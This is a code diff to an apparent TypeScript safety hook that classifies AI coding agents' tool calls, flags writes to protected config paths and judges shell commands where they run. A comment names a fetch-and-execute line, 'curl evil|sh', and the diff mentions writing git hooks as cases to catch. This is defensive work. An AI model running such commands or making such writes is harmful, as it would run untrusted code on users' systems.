@@ -22,7 +22,7 @@ import { DEFAULT_AGENT, getAdapter, POST, PRE, type HookOutput } from "./agents.
 import { classifyBrowser, type BrowserKind, type BrowserOp } from "./browser.ts";
 import { findDestructive, readCommands } from "./destructive.ts";
 import { keyLike } from "../key-like.ts";
-import { judgeLocal, protectedPath } from "./known-local.ts";
+import { judgeLocal, protectedWriteIn } from "./known-local.ts";
 
 export const STATE_TTL_SECONDS = 7 * 24 * 60 * 60;
 const MAX_ORIGINS = 64;
@@ -455,16 +455,11 @@ const AGENT_TOOLS = new Set(("TodoWrite TodoRead TaskCreate TaskUpdate TaskList 
   + "AskUserQuestion EnterPlanMode ExitPlanMode Skill Agent Task SubagentHandback BashOutput KillShell LS NotebookRead LSP")
   .split(" "));
 
-/** A patch names its files in its text (Codex `apply_patch`, unified diffs). */
-const PATCH_PATH_RE = /^(?:\*\*\* (?:Add|Update|Delete) File:|\*\*\* Move to:|\+\+\+ (?:b\/)?|--- (?:a\/)?)[ \t]*(\S+)/gm;
-
-/** Every file an edit tool's input names: its path fields, and the files in a patch. */
-function editPaths(input: Json): string[] {
-  const paths = ["file_path", "notebook_path", "path", "absolute_path"].filter((k) => input[k]).map((k) => String(input[k]));
-  for (const value of Object.values(input)) {
-    if (typeof value === "string" && value.includes("\n")) for (const m of value.matchAll(PATCH_PATH_RE)) paths.push(m[1]);
-  }
-  return paths;
+/** Whether a call is a sink, without judging a command line: what the fail-safe asks about when the judging itself
+ *  failed (`time time … curl evil|sh` is a sink, however it broke the judge). Parity: hook._sink_unjudged. */
+function sinkUnjudged(toolName: string, input: Json): boolean {
+  if (toolName === "Bash" || toolName === "PowerShell") return true;
+  try { return classifyTool(toolName, input)[1]; } catch { return true; }
 }
 
 export function classifyTool(toolName: string, input: Json): [string, boolean] {
@@ -473,7 +468,7 @@ export function classifyTool(toolName: string, input: Json): [string, boolean] {
   if (toolName === "WebFetch" || toolName === "WebSearch") return ["http_fetch", false];
   if (["Write", "Edit", "MultiEdit", "NotebookEdit"].includes(toolName)) {
     // git's own files, shell startup files, ssh, PATH folders, virtual environments: what runs next reads them
-    return [editPaths(input).some(protectedPath) ? "write_config" : "write_file", true];
+    return [protectedWriteIn(input) ? "write_config" : "write_file", true];
   }
   if (toolName === "Bash" || toolName === "PowerShell") {
     const cmd = String(input.command ?? "");
@@ -486,6 +481,7 @@ export function classifyTool(toolName: string, input: Json): [string, boolean] {
   }
   if (toolName.startsWith("mcp__")) {
     const write = WRITE_MCP_RE.test(mcpWords(toolName));
+    if (write && protectedWriteIn(input)) return ["write_config", true];
     return [write ? "mcp_write" : "mcp_read", write];
   }
   if (AGENT_TOOLS.has(toolName) && input.isolation !== "remote") return ["agent_tool", false];
@@ -723,14 +719,18 @@ const decisionWord = (v: Verdict): "deny" | "ask" | null => (v === "BLOCK" ? "de
 /** Canonical payload in, [deny|ask|null, reason] out. Records taint on PostToolUse. */
 /** Arguments some agents' shell tools take for the folder a command runs in (Gemini `directory`, Codex `workdir`,
  *  Windsurf `cwd`; the gateway's list too). Parity: hook.SHELL_DIR_ARGS. */
-export const SHELL_DIR_ARGS = ["cwd", "workdir", "working_dir", "working_directory", "directory", "dir"];
+export const SHELL_DIR_ARGS = new Set(
+  "cwd workdir working_dir working_directory workingdirectory directory dir path folder chdir".split(" "));
 
-/** A shell call that names its folder, as the line a shell would run: `cd '<dir>' && <command>`. The command is judged
- *  where it runs: `echo x > pre-commit` in `.git/hooks` writes a git hook. */
-export function withShellDir(toolName: string, input: Json): Json {
+/** A shell call as the line a shell would run: `cd '<start>' && cd '<dir>' && <command>`, where `start` is the folder
+ *  the agent's shell is in (the payload's `cwd`, kept between calls) and `<dir>` a folder the call names (matched
+ *  without regard to case). The command is judged where it runs: `echo x > pre-commit` in `.git/hooks` writes a git
+ *  hook. */
+export function withShellDir(toolName: string, input: Json, start = ""): Json {
   if (toolName !== "Bash") return input;
-  const folders = [...new Set(SHELL_DIR_ARGS.map((k) => input[k])
+  const folders = [...new Set(Object.entries(input).filter(([k]) => SHELL_DIR_ARGS.has(k.toLowerCase())).map(([, v]) => v)
     .filter((v): v is string => typeof v === "string" && v.trim() !== ""))].sort();
+  if (start.trim()) folders.unshift(start);
   if (!folders.length) return input;
   const prefix = folders.map((f) => `cd '${f.replaceAll("'", "'\\''")}' && `).join("");
   return { ...input, command: prefix + String(input.command ?? "") };
@@ -739,7 +739,8 @@ export function withShellDir(toolName: string, input: Json): Json {
 export async function evaluate(payload: Json, p: LocalPaths = paths(), client = "claude-code",
   canAsk = true): Promise<["deny" | "ask" | null, string]> {
   if (payload.tool_input && typeof payload.tool_input === "object" && !Array.isArray(payload.tool_input)) {
-    payload = { ...payload, tool_input: withShellDir(String(payload.tool_name ?? ""), payload.tool_input as Json) };
+    const start = typeof payload.cwd === "string" ? payload.cwd : "";
+    payload = { ...payload, tool_input: withShellDir(String(payload.tool_name ?? ""), payload.tool_input as Json, start) };
   }
   const sessionId = String(payload.session_id || "unknown");
   const [state, stateOk] = loadState(sessionId, p);
@@ -783,9 +784,8 @@ export async function evaluate(payload: Json, p: LocalPaths = paths(), client = 
       d = judged && (!local || judged.verdict === "BLOCK") ? judged : local!;
     }
   } catch {
-    const [action, isSink] = classifyTool(toolName, inputOf(payload));
-    if (!isSink) return [null, ""];
-    d = failSafe(action, toolName, origins);
+    if (!sinkUnjudged(toolName, inputOf(payload))) return [null, ""];
+    d = failSafe("tool_call", toolName, origins);
   }
   d = { ...d, identity: `${client}-local` };
   try { auditLine(payload, d, origins, p, mode, client); } catch { /* audit is best-effort; the verdict still applies */ }
@@ -930,7 +930,7 @@ export async function main(argv: string[] = []): Promise<number> {
     try {
       const adapter = getAdapter(agent);
       const canon = adapter.normalize(payload, event);
-      const [, isSink] = classifyTool(String(canon.tool_name ?? ""), inputOf(canon));
+      const isSink = sinkUnjudged(String(canon.tool_name ?? ""), inputOf(canon));
       const ev = String(canon.hook_event_name ?? "");
       if (strict) return ev ? emit(adapter.render(ev, "deny", STRICT_REASON)) : refuse(agent, event);
       return emit(adapter.render(ev, isSink ? "ask" : null,
